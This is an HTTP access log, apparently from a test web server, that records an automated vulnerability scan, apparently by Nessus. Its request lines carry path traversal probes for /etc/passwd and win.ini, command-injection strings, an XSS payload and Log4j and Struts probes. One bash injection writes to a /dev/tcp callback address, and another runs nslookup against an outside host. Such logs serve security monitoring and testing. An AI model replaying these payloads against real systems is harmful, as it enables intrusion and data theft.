+2026-12-11 13:36:12,327 INFO 10.96.24.11 - "GET /cgi-bin/count.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:12,417 INFO 10.96.24.11 - "GET //${1642598744+5}.action HTTP/1.1" 404 -
+2026-12-11 13:36:12,612 INFO 10.96.24.11 - "GET /?class.classLoader.URLs[0]=struts_2_3_16_1_classloader_manipulation-1797014172 HTTP/1.1" 200 -
+2026-12-11 13:36:13,013 INFO 10.96.24.11 - "GET //struts/webconsole.html HTTP/1.1" 404 -
+2026-12-11 13:36:13,320 INFO 10.96.24.11 - code 400, message Bad HTTP/0.9 request type ('\x16\x03\x01\x00£\x01\x00\x00\x9f\x03\x01+ºÚ\x9d¬Ö\x92õ')
+2026-12-11 13:36:13,321 INFO 10.96.24.11 - " £  +ºÚ¬ÖõS ½/hÖîíTÛJ!tî" 400 -
+2026-12-11 13:36:13,519 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:36:13,520 INFO 10.96.24.11 - "GET /.anydomain.test HTTP/1.0" 404 -
+2026-12-11 13:36:13,812 INFO 10.96.24.11 - "POST /javax.faces.resource/dynamiccontent.properties.xhtml HTTP/1.1" 404 -
+2026-12-11 13:36:13,817 INFO 10.96.24.11 - "GET /etc/mnt_info.csv HTTP/1.1" 404 -
+2026-12-11 13:36:14,118 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:36:14,122 INFO 10.96.24.11 - "GET /.well-known/jwks.json HTTP/1.1" 404 -
+2026-12-11 13:36:14,519 INFO 10.96.24.11 - "GET /jwks.json HTTP/1.1" 404 -
+2026-12-11 13:36:14,617 INFO 10.96.24.11 - "GET /xsql/demo/airport/airport.xsql?xml-stylesheet=none HTTP/1.1" 404 -
+2026-12-11 13:36:14,721 INFO 10.96.24.11 - "GET /.well-known/jwks HTTP/1.1" 404 -
+2026-12-11 13:36:15,212 INFO 10.96.24.11 - "POST /OA_HTML/configurator/UiServlet HTTP/1.1" 404 -
+2026-12-11 13:36:15,213 INFO 10.96.24.11 - "GET /api/.well-known/jwks.json HTTP/1.1" 404 -
+2026-12-11 13:36:15,317 INFO 10.96.24.11 - "GET /auth/.well-known/jwks.json HTTP/1.1" 404 -
+2026-12-11 13:36:15,424 INFO 10.96.24.11 - "GET /oauth/.well-known/jwks.json HTTP/1.1" 404 -
+2026-12-11 13:36:15,625 INFO 10.96.24.11 - "GET /oauth2/.well-known/jwks.json HTTP/1.1" 404 -
+2026-12-11 13:36:15,824 INFO 10.96.24.11 - "GET /.well-known/oauth/jwks.json HTTP/1.1" 404 -
+2026-12-11 13:36:15,914 INFO 10.96.24.11 - "GET /v1/.well-known/jwks.json HTTP/1.1" 404 -
+2026-12-11 13:36:16,332 INFO 10.96.24.11 - "GET /OvCgi/freeIPaddrs.ovpl?netnum=127.0.0.1&netmask=255.255.255.0&netid=127.0.0.1%20|%20id| HTTP/1.1" 404 -
+2026-12-11 13:36:16,717 INFO 10.96.24.11 - "GET /setup/setup-/../../log.jsp?log=info&mode=asc&lines=10 HTTP/1.1" 404 -
+2026-12-11 13:36:16,830 INFO 10.96.24.11 - "GET /lcgi/sewse.nlm?sys:/novonyx/suitespot/docs/sewse/viewcode.jse+httplist+httplist/../../../../../system/autoexec.ncf HTTP/1.1" 404 -
+2026-12-11 13:36:17,117 INFO 10.96.24.11 - "GET /api/getServices?name[]=$(/bin/bash%20-c%20%22nslookup%20log4shell-generic-5B3k9j7t4dvqozc6Di2lten.w.nessus.org) HTTP/1.1" 404 -
+2026-12-11 13:36:17,818 INFO 10.96.24.11 - "GET /cgi-bin/Count.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:20,531 INFO 10.96.24.11 - "POST / HTTP/1.1" 404 -
+2026-12-11 13:36:20,832 INFO 10.96.24.11 - "GET /././.. HTTP/1.1" 404 -
+2026-12-11 13:36:20,933 INFO 10.96.24.11 - "GET ././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././././../../../../../../../../ HTTP/1.1" 404 -
+2026-12-11 13:36:21,618 INFO 10.96.24.11 - "GET /version HTTP/1.1" 404 -
+2026-12-11 13:36:21,823 INFO 10.96.24.11 - "GET /.%252e/.%252e/.%252e/.%252e/windows/win.ini HTTP/1.1" 404 -
+2026-12-11 13:36:22,015 INFO 10.96.24.11 - "GET /.%252e/.%252e/.%252e/.%252e/winnt/win.ini HTTP/1.1" 404 -
+2026-12-11 13:36:22,134 INFO 10.96.24.11 - "GET /.%252e/.%252e/.%252e/.%252e/.%252e/.%252e/.%252e/etc/passwd HTTP/1.1" 404 -
+2026-12-11 13:36:22,329 INFO 10.96.24.11 - "GET /api/getServices?name[]=$(bash%20-c%20%22echo%20exploited_port[8765]by_nessus%20%3E/dev/tcp/172.17.0.24/44435") HTTP/1.1" 404 -
+2026-12-11 13:36:22,719 INFO 10.96.24.11 - "GET /search?NS-query-pat=..\..\..\..\..\..\..\..\winnt\win.ini HTTP/1.1" 404 -
+2026-12-11 13:36:22,834 INFO 10.96.24.11 - "GET /search?NS-query-pat=../../../../../../../../../etc/passwd HTTP/1.1" 404 -
+2026-12-11 13:36:23,123 INFO 10.96.24.11 - "GET /cgi-bin/faqmanager.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:23,214 INFO 10.96.24.11 - "GET /ifx/?LO=../../../../../etc/passwd HTTP/1.1" 404 -
+2026-12-11 13:36:23,330 INFO 10.96.24.11 - "GET /status.xsl. HTTP/1.1" 404 -
+2026-12-11 13:36:23,617 INFO 10.96.24.11 - "GET /cdOqNQ6O5jJd HTTP/1.1" 404 -
+2026-12-11 13:36:23,721 INFO 10.96.24.11 - code 501, message Unsupported method ('PUT')
+2026-12-11 13:36:23,721 INFO 10.96.24.11 - "PUT /cdOqNQ6O5jJd HTTP/1.1" 501 -
+2026-12-11 13:36:23,928 INFO 10.96.24.11 - "GET /cdOqNQ6O5jJd HTTP/1.1" 404 -
+2026-12-11 13:36:24,312 INFO 10.96.24.11 - "POST /vendor/htmlawed/htmlawed/htmLawedTest.php HTTP/1.1" 404 -
+2026-12-11 13:36:24,415 INFO 10.96.24.11 - "POST /glpi/vendor/htmlawed/htmlawed/htmLawedTest.php HTTP/1.1" 404 -
+2026-12-11 13:36:27,421 INFO 10.96.24.11 - "GET /remote/fgt_lang?lang=/../../../..//////////dev/cmdb/sslvpn_websession HTTP/1.1" 404 -
+2026-12-11 13:36:27,613 INFO 10.96.24.11 - "POST /FormHandler.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:27,913 INFO 10.96.24.11 - "GET /cgi-bin/faqmanager.cgi?toc=/etc/passwd%00 HTTP/1.1" 404 -
+2026-12-11 13:36:27,923 INFO 10.96.24.11 - "POST http://127.0.0.1/iControl/iControlPortal.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:28,424 INFO 10.96.24.11 - "GET /cgi-bin/FormHandler.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:28,426 INFO 10.96.24.11 - "GET /DB4Web/ace67ffbcfea:23/foo HTTP/1.1" 404 -
+2026-12-11 13:36:28,626 INFO 10.96.24.11 - "GET /WebInterface/ HTTP/1.1" 404 -
+2026-12-11 13:36:29,117 INFO 10.96.24.11 - "GET /WebInterface HTTP/1.1" 404 -
+2026-12-11 13:36:29,216 INFO 10.96.24.11 - "GET /CFIDE/administrator/index.cfm HTTP/1.1" 404 -
+2026-12-11 13:36:29,519 INFO 10.96.24.11 - "GET /backend/settings/oauth_adfs?hostname=10.64.199.11 HTTP/1.1" 404 -
+2026-12-11 13:36:29,521 INFO 10.96.24.11 - "GET /cwhp/XmpFileDownloadServlet?parameterName=downloadDoc&downloadDirectory=..\..\..\Windows\System32\drivers\etc\&readmeText=1 HTTP/1.1" 404 -
+2026-12-11 13:36:29,731 INFO 10.96.24.11 - "GET /dev/ HTTP/1.1" 404 -
+2026-12-11 13:36:29,930 INFO 10.96.24.11 - "GET /gui/ HTTP/1.1" 404 -
+2026-12-11 13:36:30,212 INFO 10.96.24.11 - "GET /gui/ HTTP/1.1" 404 -
+2026-12-11 13:36:30,230 INFO 10.96.24.11 - "GET /axis/DirectDownload.jsp HTTP/1.1" 404 -
+2026-12-11 13:36:30,423 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:36:30,526 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:36:30,731 INFO 10.96.24.11 - "GET /_mt/mt.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:30,825 INFO 10.96.24.11 - "GET /_mt/mt.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:30,917 INFO 10.96.24.11 - "GET /admin.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:31,018 INFO 10.96.24.11 - "GET /admin.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:31,023 INFO 10.96.24.11 - "GET /administrator.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:31,113 INFO 10.96.24.11 - "GET /administrator.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:31,127 INFO 10.96.24.11 - "GET /buglist.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:31,225 INFO 10.96.24.11 - "GET /buglist.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:31,313 INFO 10.96.24.11 - "GET /cgi/mid.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:31,722 INFO 10.96.24.11 - "GET /cgi/mid.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:31,724 INFO 10.96.24.11 - "GET /cgi-bin/admin HTTP/1.1" 404 -
+2026-12-11 13:36:31,817 INFO 10.96.24.11 - "GET /cgi-bin/admin HTTP/1.1" 404 -
+2026-12-11 13:36:31,828 INFO 10.96.24.11 - "GET /cgi-bin/admin.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:31,917 INFO 10.96.24.11 - "GET /cgi-bin/admin.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:32,119 INFO 10.96.24.11 - "GET /cgi-bin/admin.pl HTTP/1.1" 404 -
+2026-12-11 13:36:32,218 INFO 10.96.24.11 - "GET /cgi-bin/admin.pl HTTP/1.1" 404 -
+2026-12-11 13:36:32,219 INFO 10.96.24.11 - "GET /cgi-bin/administrator HTTP/1.1" 404 -
+2026-12-11 13:36:32,316 INFO 10.96.24.11 - "GET /cgi-bin/administrator.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:32,318 INFO 10.96.24.11 - "GET /cgi-bin/administrator HTTP/1.1" 404 -
+2026-12-11 13:36:32,631 INFO 10.96.24.11 - "GET /cgi-bin/administrator.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:32,631 INFO 10.96.24.11 - "GET /cgi-bin/agorn.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:32,915 INFO 10.96.24.11 - "GET /cgi-bin/bugreport.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:32,916 INFO 10.96.24.11 - "GET /cgi-bin/agorn.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:33,016 INFO 10.96.24.11 - "GET /cgi-bin/bugreport.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:33,019 INFO 10.96.24.11 - "GET /cgi-bin/cart.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:33,229 INFO 10.96.24.11 - "GET /cgi-bin/cart.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:33,230 INFO 10.96.24.11 - "GET /cgi-bin/clwarn.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:33,423 INFO 10.96.24.11 - "GET /cgi-bin/count.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:33,423 INFO 10.96.24.11 - "GET /cgi-bin/clwarn.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:33,520 INFO 10.96.24.11 - "GET /cgi-bin/Count.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:33,520 INFO 10.96.24.11 - "GET /cgi-bin/count.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:33,713 INFO 10.96.24.11 - "GET /cgi-bin/faqmanager.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:33,714 INFO 10.96.24.11 - "GET /cgi-bin/Count.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:33,728 INFO 10.96.24.11 - "GET /cgi-bin/FormHandler.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:33,732 INFO 10.96.24.11 - "GET /cgi-bin/faqmanager.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:33,822 INFO 10.96.24.11 - "GET /cgi-bin/FormMail.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:33,825 INFO 10.96.24.11 - "GET /cgi-bin/FormHandler.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:33,915 INFO 10.96.24.11 - "GET /cgi-bin/FormMail.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:33,921 INFO 10.96.24.11 - "GET /cgi-bin/guestbook.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:33,928 INFO 10.96.24.11 - "GET /cgi-bin/FormMail.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:34,018 INFO 10.96.24.11 - "GET /cgi-bin/help.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:34,119 INFO 10.96.24.11 - "GET /cgi-bin/guestbook.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:34,127 INFO 10.96.24.11 - "GET /cgi-bin/hi HTTP/1.1" 404 -
+2026-12-11 13:36:34,217 INFO 10.96.24.11 - "GET /cgi-bin/help.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:34,217 INFO 10.96.24.11 - "GET /cgi-bin/index.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:34,318 INFO 10.96.24.11 - "GET /cgi-bin/index.pl HTTP/1.1" 404 -
+2026-12-11 13:36:34,319 INFO 10.96.24.11 - "GET /cgi-bin/hi HTTP/1.1" 404 -
+2026-12-11 13:36:34,417 INFO 10.96.24.11 - "GET /cgi-bin/index.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:34,418 INFO 10.96.24.11 - "GET /cgi-bin/index.sh HTTP/1.1" 404 -
+2026-12-11 13:36:34,523 INFO 10.96.24.11 - "GET /cgi-bin/index.pl HTTP/1.1" 404 -
+2026-12-11 13:36:34,523 INFO 10.96.24.11 - "GET /cgi-bin/login.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:34,626 INFO 10.96.24.11 - "GET /cgi-bin/mailit.pl HTTP/1.1" 404 -
+2026-12-11 13:36:34,626 INFO 10.96.24.11 - "GET /cgi-bin/index.sh HTTP/1.1" 404 -
+2026-12-11 13:36:34,716 INFO 10.96.24.11 - "GET /cgi-bin/login HTTP/1.1" 404 -
+2026-12-11 13:36:34,717 INFO 10.96.24.11 - "GET /cgi-bin/mt/mt-check.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:34,816 INFO 10.96.24.11 - "GET /cgi-bin/login.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:34,817 INFO 10.96.24.11 - "GET /cgi-bin/mt/mt-load.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:35,125 INFO 10.96.24.11 - "GET /cgi-bin/mt-static/mt-check.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:35,212 INFO 10.96.24.11 - "GET /cgi-bin/mailit.pl HTTP/1.1" 404 -
+2026-12-11 13:36:35,234 INFO 10.96.24.11 - "GET /cgi-bin/mt-static/mt-load.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:35,313 INFO 10.96.24.11 - "GET /cgi-bin/mt/mt-check.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:35,422 INFO 10.96.24.11 - "GET /cgi-bin/ncbook/book.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:35,430 INFO 10.96.24.11 - "GET /cgi-bin/mt/mt-load.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:35,438 INFO 10.96.24.11 - "GET /cgi-bin/printenv HTTP/1.1" 404 -
+2026-12-11 13:36:35,720 INFO 10.96.24.11 - "GET /cgi-bin/mt-static/mt-check.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:35,831 INFO 10.96.24.11 - "GET /cgi-bin/printenv.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:35,917 INFO 10.96.24.11 - "GET /cgi-bin/mt-static/mt-load.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:36,114 INFO 10.96.24.11 - "GET /cgi-bin/quickstore.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:36,214 INFO 10.96.24.11 - "GET /cgi-bin/ncbook/book.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:36,222 INFO 10.96.24.11 - "GET /cgi-bin/search HTTP/1.1" 404 -
+2026-12-11 13:36:36,312 INFO 10.96.24.11 - "GET /cgi-bin/printenv HTTP/1.1" 404 -
+2026-12-11 13:36:36,324 INFO 10.96.24.11 - "GET /cgi-bin/search.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:36,418 INFO 10.96.24.11 - "GET /cgi-bin/printenv.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:36,424 INFO 10.96.24.11 - "GET /cgi-bin/search/search.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:36,433 INFO 10.96.24.11 - "GET /cgi-bin/quickstore.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:36,513 INFO 10.96.24.11 - "GET /cgi-bin/status HTTP/1.1" 404 -
+2026-12-11 13:36:36,520 INFO 10.96.24.11 - "GET /cgi-bin/search HTTP/1.1" 404 -
+2026-12-11 13:36:36,525 INFO 10.96.24.11 - "GET /cgi-bin/status.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:36,533 INFO 10.96.24.11 - "GET /cgi-bin/search.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:36,617 INFO 10.96.24.11 - "GET /cgi-bin/test.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:36,627 INFO 10.96.24.11 - "GET /cgi-bin/search/search.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:36,630 INFO 10.96.24.11 - "GET /cgi-bin/test.sh HTTP/1.1" 404 -
+2026-12-11 13:36:36,826 INFO 10.96.24.11 - "GET /cgi-bin/status HTTP/1.1" 404 -
+2026-12-11 13:36:36,922 INFO 10.96.24.11 - "GET /cgi-bin/test-cgi HTTP/1.1" 404 -
+2026-12-11 13:36:36,928 INFO 10.96.24.11 - "GET /cgi-bin/status.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:39,117 INFO 10.96.24.11 - "POST /cgi-bin/file_transfer.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:39,123 INFO 10.96.24.11 - "GET /cgi-bin/guestbook.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:39,129 INFO 10.96.24.11 - "GET /logon?onok=%22%3e%3cscript%3ealert%28%27axon_logon_xss.nasl%27%29%3c%2fscript%3e HTTP/1.1" 404 -
+2026-12-11 13:36:42,326 INFO 10.96.24.11 - "GET /error_page.htm HTTP/1.1" 404 -
+2026-12-11 13:36:42,326 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:36:46,513 INFO 10.96.24.11 - code 400, message Bad HTTP/0.9 request type ('¬í\x00\x05sr\x00>org.apache.logging.log4j.core.impl.Log4jLogEvent$LogEventProxy\x88-\x9a\x7f²^Ãý\x03\x00\x11Z\x00')
+2026-12-11 13:36:46,526 INFO 10.96.24.11 - "GET /note.txt?F_notini=&T_note=&nomentreprise=blah&filenote=../../windows/win.ini HTTP/1.1" 404 -
+2026-12-11 13:36:47,319 INFO 10.96.24.11 - "GET /cgi-bin/help.cgi HTTP/1.1" 404 -
+2026-12-11 13:36:51,623 INFO 10.96.24.11 - "GET /note.txt?F_notini=&T_note=&nomentreprise=blah&filenote=../../winnt/win.ini HTTP/1.1" 404 -
+2026-12-11 13:36:51,630 INFO 10.96.24.11 - code 400, message Bad HTTP/0.9 request type ('¬í\x00\x05sr\x00>org.apache.logging.log4j.core.impl.Log4jLogEvent$LogEventProxy\x88-\x9a\x7f²^Ãý\x03\x00\x11Z\x00')
+2026-12-11 13:36:57,616 INFO 10.96.24.11 - "GET /cgi-bin/hi HTTP/1.1" 404 -
+2026-12-11 13:37:09,126 INFO 10.96.24.11 - "GET /cgi-bin/index.cgi HTTP/1.1" 404 -
+2026-12-11 13:37:21,526 INFO 10.96.24.11 - "GET /cgi-bin/index.pl HTTP/1.1" 404 -
+2026-12-11 13:37:34,925 INFO 10.96.24.11 - "GET /cgi-bin/index.sh HTTP/1.1" 404 -
+2026-12-11 13:37:49,213 INFO 10.96.24.11 - "GET /cgi-bin/login.cgi HTTP/1.1" 404 -
+2026-12-11 13:38:04,427 INFO 10.96.24.11 - "GET /cgi-bin/mailit.pl HTTP/1.1" 404 -
+2026-12-11 13:38:20,922 INFO 10.96.24.11 - "GET /cgi-bin/mt/mt-check.cgi HTTP/1.1" 404 -
+2026-12-11 13:38:38,430 INFO 10.96.24.11 - "GET /cgi-bin/mt/mt-load.cgi HTTP/1.1" 404 -
+2026-12-11 13:38:56,925 INFO 10.96.24.11 - "GET /cgi-bin/mt-static/mt-check.cgi HTTP/1.1" 404 -
+2026-12-11 13:39:16,412 INFO 10.96.24.11 - "GET /cgi-bin/mt-static/mt-load.cgi HTTP/1.1" 404 -
+2026-12-11 13:39:36,615 INFO 10.96.24.11 - "GET /cgi-bin/ncbook/book.cgi HTTP/1.1" 404 -
+2026-12-11 13:39:57,723 INFO 10.96.24.11 - "GET /cgi-bin/printenv HTTP/1.1" 404 -
+2026-12-11 13:40:20,119 INFO 10.96.24.11 - "GET /cgi-bin/printenv.cgi HTTP/1.1" 404 -
+2026-12-11 13:40:43,218 INFO 10.96.24.11 - "GET /cgi-bin/quickstore.cgi HTTP/1.1" 404 -
+2026-12-11 13:41:07,418 INFO 10.96.24.11 - "GET /cgi-bin/search HTTP/1.1" 404 -
+2026-12-11 13:41:32,516 INFO 10.96.24.11 - "GET /cgi-bin/search.cgi HTTP/1.1" 404 -
+2026-12-11 13:41:53,522 INFO 10.96.24.11 - "GET /xwhxybkk HTTP/1.1" 404 -
+2026-12-11 13:42:03,517 INFO 10.53.36.77 - "POST /api/export HTTP/1.1" 200 -
+2026-12-11 13:42:44,812 INFO 10.96.24.11 - "GET /cgi-bin/search/search.cgi HTTP/1.1" 404 -
+2026-12-11 13:43:11,925 INFO 10.96.24.11 - "GET /cgi-bin/status HTTP/1.1" 404 -
+2026-12-11 13:43:40,126 INFO 10.96.24.11 - "GET /cgi-bin/status.cgi HTTP/1.1" 404 -
+2026-12-11 13:43:46,238 INFO 10.53.36.77 - "POST /api/export HTTP/1.1" 200 -
+2026-12-11 13:44:02,450 INFO 10.53.36.77 - "POST /api/export HTTP/1.1" 200 -
+2026-12-11 13:44:09,316 INFO 10.96.24.11 - "GET /cgi-bin/test.cgi HTTP/1.1" 404 -
+2026-12-11 13:44:39,418 INFO 10.96.24.11 - "GET /cgi-bin/test.sh HTTP/1.1" 404 -
+2026-12-11 13:45:10,517 INFO 10.96.24.11 - "GET /cgi-bin/test-cgi HTTP/1.1" 404 -
+2026-12-11 13:45:42,617 INFO 10.96.24.11 - "GET /cgi-bin/upload.cgi HTTP/1.1" 404 -
+2026-12-11 13:46:15,816 INFO 10.96.24.11 - "GET /cgi-bin/urlcount.cgi HTTP/1.1" 404 -
+2026-12-11 13:46:49,920 INFO 10.96.24.11 - "GET /cgi-bin/viewcvs.cgi HTTP/1.1" 404 -
+2026-12-11 13:47:25,018 INFO 10.96.24.11 - "GET /cgi-bin/wa HTTP/1.1" 404 -
+2026-12-11 13:48:00,119 INFO 10.96.24.11 - "GET /cgi-bin/wa.cgi HTTP/1.1" 404 -
+2026-12-11 13:48:35,218 INFO 10.96.24.11 - "GET /cgi-bin/wa.exe HTTP/1.1" 404 -
